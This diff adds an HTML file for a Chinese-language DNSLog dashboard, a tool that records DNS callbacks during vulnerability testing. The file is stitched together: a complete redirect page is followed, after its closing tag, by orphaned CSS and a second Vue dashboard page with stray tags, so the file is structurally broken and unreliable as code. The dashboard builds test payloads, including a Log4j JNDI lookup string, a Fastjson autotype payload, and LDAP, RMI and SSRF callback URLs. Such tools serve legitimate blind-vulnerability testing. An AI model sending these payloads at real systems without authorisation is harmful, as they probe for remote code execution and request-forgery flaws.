@@ -1,0 +1,393 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>DNSLog - 跳转中...</title>
+    <style>
+        body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif; background: #ffffff; color: #333; }
+        .wrap { max-width: 640px; margin: 12vh auto; text-align: center; }
+        .card { border: 1px solid #e2e8f0; border-radius: 10px; padding: 28px; box-shadow: 0 6px 20px rgba(0,0,0,0.06); }
+        .title { font-size: 22px; color: #2d3748; margin-bottom: 8px; }
+        .desc { color: #718096; font-size: 14px; }
+    </style>
+</head>
+<body>
+    <div class="wrap">
+        <div class="card">
+            <div class="title">正在跳转...</div>
+            <div class="desc">如果没有自动跳转，请手动访问 <a href="/login">/login</a></div>
+        </div>
+    </div>
+    <script>
+        (function() {
+            try {
+                var token = localStorage.getItem('jwt_token');
+                if (token && typeof token === 'string' && token.length > 0) {
+                    window.location.replace('/admin');
+                } else {
+                    window.location.replace('/login');
+                }
+            } catch (e) {
+                window.location.replace('/login');
+            }
+        })();
+    </script>
+</body>
+</html>
+        
+        .modern-table tr:nth-child(even) {
+            background: #fafafa;
+        }
+        
+        .modern-table tr:nth-child(even):hover {
+            background: #f0f4f8;
+        }
+        
+        .no-data {
+            text-align: center;
+            padding: 40px;
+            color: #718096;
+            font-size: 16px;
+        }
+        
+        .no-data i {
+            font-size: 48px;
+            margin-bottom: 15px;
+            display: block;
+            opacity: 0.5;
+        }
+        
+        .record-type {
+            background: #4299e1;
+            color: white;
+            padding: 4px 8px;
+            border-radius: 4px;
+            font-size: 12px;
+            font-weight: bold;
+        }
+        
+        .ip-address {
+            font-family: 'Courier New', monospace;
+            background: #f7fafc;
+            padding: 4px 8px;
+            border-radius: 4px;
+        }
+        
+        .subdomain {
+            font-family: 'Courier New', monospace;
+            color: #4299e1;
+            font-weight: 600;
+            word-break: break-all;
+        }
+        
+        .footer {
+            text-align: center;
+            margin-top: 40px;
+            padding: 20px;
+            color: #718096;
+        }
+        
+        @media (max-width: 768px) {
+            .container {
+                padding: 10px;
+            }
+            
+            .header h1 {
+                font-size: 2rem;
+            }
+            
+            .domain-selector {
+                flex-direction: column;
+                align-items: stretch;
+            }
+            
+            .action-buttons {
+                flex-direction: column;
+            }
+            
+            .btn {
+                width: 100%;
+                margin-bottom: 10px;
+            }
+            
+            .modern-table {
+                font-size: 12px;
+            }
+            
+            .modern-table th,
+            .modern-table td {
+                padding: 8px 6px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>🔍 DNSLog</h1>
+            <p>实时DNS查询记录监控系统</p>
+        </div>
+        
+        <div id="app">
+            <div class="control-panel">
+                <div class="domain-selector">
+                    <label for="domainSelect">选择监控域名:</label>
+                    <select id="domainSelect" v-model="selectedDomain" @change="onDomainChange">
+                        <option v-for="domain in availableDomains" :key="domain" :value="domain">{{ domain }}</option>
+                    </select>
+                    <button type="button" @click="showAdminPanel" class="btn btn-primary">
+                        ⚙️ 管理后台
+                    </button>
+                </div>
+                
+                <div class="action-buttons">
+                    <button type="button" @click="GetDomain" class="btn btn-success">
+                        🔄 刷新记录
+                    </button>
+                    <button type="button" @click="GenPayload" class="btn btn-secondary">
+                        📋 生成随机子域名
+                    </button>
+                    <button type="button" @click="Clean" class="btn btn-danger">
+                        🗑️ 清空记录
+                    </button>
+                </div>
+            </div>
+            
+            <div v-if="randDomain !== ''" class="payload-section">
+                <h3>🎯 测试载荷</h3>
+                <div class="domain-display">{{ randDomain }}</div>
+                <div v-for="(item, key) in payload" :key="key" class="payload-item">
+                    <strong>{{ key }}:</strong>
+                    <code>{{ item.replace("domain", randDomain) }}</code>
+                </div>
+            </div>
+            
+            <div class="records-section">
+                <h2>📊 DNS查询记录</h2>
+                <div class="table-container">
+                    <table class="modern-table">
+                        <thead>
+                            <tr>
+                                <th>查询域名</th>
+                                <th>记录类型</th>
+                                <th>IP地址</th>
+                                <th>IP位置</th>
+                                <th>查询时间</th>
+                            </tr>
+                        </thead>
+                        <tbody>
+                            <tr v-if="DnsData === '' || DnsData.length === 0">
+                                <td colspan="5" class="no-data">
+                                    <i>📭</i>
+                                    暂无DNS查询记录
+                                </td>
+                            </tr>
+                            <tr v-for="item in DnsData" :key="item.time + item.subdomain">
+                                <td class="subdomain">{{ item.subdomain }}</td>
+                                <td><span class="record-type">{{ item.type }}</span></td>
+                                <td class="ip-address">{{ item.ipaddress }}</td>
+                                <td>{{ item.iplocation }}</td>
+                                <td>{{ item.time }}</td>
+                            </tr>
+                        </tbody>
+                    </table>
+                </div>
+            </div>
+        </div>
+        
+        <div class="footer">
+            <p>© 2024 DNSLog - 专业的DNS查询监控工具</p>
+        </div>
+    </div>
+</div>
+<script>
+    function formatTimeToStr(timestamp) {
+        // 如果时间戳是秒级的，转换为毫秒级
+        if (timestamp < 10000000000) {
+            timestamp = timestamp * 1000;
+        }
+        
+        const date = new Date(timestamp);
+        
+        // 检查日期是否有效
+        if (isNaN(date.getTime())) {
+            return "Invalid Date";
+        }
+        
+        const year = date.getFullYear();
+        const month = String(date.getMonth() + 1).padStart(2, '0');
+        const day = String(date.getDate()).padStart(2, '0');
+        const hours = String(date.getHours()).padStart(2, '0');
+        const minutes = String(date.getMinutes()).padStart(2, '0');
+        const seconds = String(date.getSeconds()).padStart(2, '0');
+        
+        return `${year}/${month}/${day} ${hours}:${minutes}:${seconds}`;
+    }
+
+    function randomStr() {
+        const chars = 'abcdefhijkmnprstwxyz1234567890';
+        let randStr = "";
+        for (i = 0; i < 5; i++) {
+            randStr += chars.charAt(Math.floor(Math.random() * chars.length));
+        }
+        return randStr
+    }
+</script>
+<script>
+    var app = new Vue({
+        el: '#app',
+        data: {
+            DnsData: "",
+            Token: "",
+            domain: "",
+            selectedDomain: "",
+            availableDomains: [],
+            randDomain: "",
+            payload: {
+                "Log4j": "${jndi:ldap://domain:9999/aaa}",
+                "Fastjson": '{"@type":"java.net.Inet4Address","val":"domain"}',
+                "SSRF": "",
+            },
+        },
+        methods: {
+            getAuthHeaders: function() {
+                const jwtToken = localStorage.getItem("jwt_token");
+                // 优先使用登录时保存的BA认证信息，如果没有则使用模板变量
+                const basicAuthCredentials = localStorage.getItem("basicAuthCredentials") || window.basicAuthCredentials;
+                
+                return {
+                    'Authorization': 'Basic ' + basicAuthCredentials,
+                    'X-JWT-Token': jwtToken
+                };
+            },
+            GetDomain: function () {
+                // 构建API URL，如果选择了特定域名，添加subdomain参数
+                let apiUrl = "/api/getDnsData";
+                if (this.selectedDomain && this.selectedDomain !== this.domain) {
+                    apiUrl += "?subdomain=" + encodeURIComponent(this.selectedDomain);
+                }
+                
+                axios.get(apiUrl, {
+                    headers: this.getAuthHeaders()
+                }).then(
+                    res => {
+                        console.log(res.data);
+                        if (res.data.code !== 200) {
+                            alert("认证失败");
+                            localStorage.removeItem("jwt_token");
+                            window.location.href = "/login";
+                            return
+                        }
+                        console.log(res['data'])
+                        if (res['data']['data'].length > 0) {
+                            // let DnsData = JSON.parse(res['data']['data']).reverse();
+                            for (let i = 0; i < res['data']['data'].length; i++) {
+                                res['data']['data'][i].time = formatTimeToStr(res['data']['data'][i].time)
+                            }
+                            this.DnsData = res['data']['data']
+                        } else {
+                            this.DnsData = ""
+                        }
+                    }
+                )
+            },
+            Clean: function () {
+                axios.get("/api/clean", {
+                    headers: this.getAuthHeaders()
+                }).then()
+                this.DnsData = ""
+            },
+            GenPayload: function () {
+                let currentDomain = this.selectedDomain || this.domain;
+                let randDomain = randomStr() + "." + currentDomain;
+                let domUrl = document.createElement("input");
+                domUrl.value = randDomain;
+                domUrl.id = "creatDom";
+                document.body.appendChild(domUrl);
+                domUrl.select(); // 选择对象
+                document.execCommand("Copy"); // 执行浏览器复制命令
+                let creatDom = document.getElementById("creatDom");
+                creatDom.parentNode.removeChild(creatDom);
+                let subdomain = this.domain.split(".")[0]
+                this.payload["SSRF"] = location.protocol + "//" + location.host + "/" + subdomain + "/"
+                this.payload["LDAP"] = 'ldap://' + location.host + '/' + subdomain
+                this.payload["RMI"] = 'rmi://' + location.host + '/' + subdomain
+                app.randDomain = randDomain
+                alert("复制成功");
+            },
+            onDomainChange: function() {
+                localStorage.setItem("selectedDomain", this.selectedDomain);
+                this.randDomain = ""; // 清空之前的随机域名
+                this.GetDomain(); // 自动刷新DNS数据
+            },
+            showAdminPanel: function() {
+                window.open('/admin', '_blank');
+            },
+            loadAvailableDomains: function() {
+                // 从API获取可用域名列表
+                axios.get("/api/available-domains", {
+                    headers: this.getAuthHeaders()
+                }).then(
+                    res => {
+                        if (res.data.code === 200 && res.data.data) {
+                            this.availableDomains = res.data.data;
+                            
+                            // 设置默认选中域名
+                            let savedDomain = localStorage.getItem("selectedDomain");
+                            if (savedDomain && this.availableDomains.includes(savedDomain)) {
+                                this.selectedDomain = savedDomain;
+                            } else if (this.availableDomains.length > 0) {
+                                this.selectedDomain = this.availableDomains[0];
+                            }
+                        } else {
+                            // 如果API失败，使用默认域名
+                            this.availableDomains = [this.domain];
+                            this.selectedDomain = this.domain;
+                        }
+                    }
+                ).catch(error => {
+                    console.error("获取域名列表失败:", error);
+                    // 如果API失败，使用默认域名
+                    this.availableDomains = [this.domain];
+                    this.selectedDomain = this.domain;
+                });
+            }
+        },
+        mounted() {
+            this.loadAvailableDomains();
+            
+            // 检查JWT token
+            const jwtToken = localStorage.getItem("jwt_token");
+            if (!jwtToken) {
+                // 如果没有JWT token，重定向到登录页面
+                window.location.href = "/login";
+                return;
+            }
+            
+            // 验证JWT token
+            axios.get("/api/verify-jwt", {
+                headers: this.getAuthHeaders()
+            }).then(res => {
+                if (res.data.code === 200) {
+                    // JWT有效，设置默认域名
+                    this.Token = "admin"; // 默认用户
+                    if (this.availableDomains.length > 0) {
+                        this.domain = this.availableDomains[0];
+                    }
+                } else {
+                    // JWT无效，重定向到登录页面
+                    localStorage.removeItem("jwt_token");
+                    window.location.href = "/login";
+                }
+            }).catch(error => {
+                console.error("JWT验证失败:", error);
+                localStorage.removeItem("jwt_token");
+                window.location.href = "/login";
+            });
+        },
+    });
+    setInterval("app.GetDomain()", 3000);
+</script>
+
+</html>
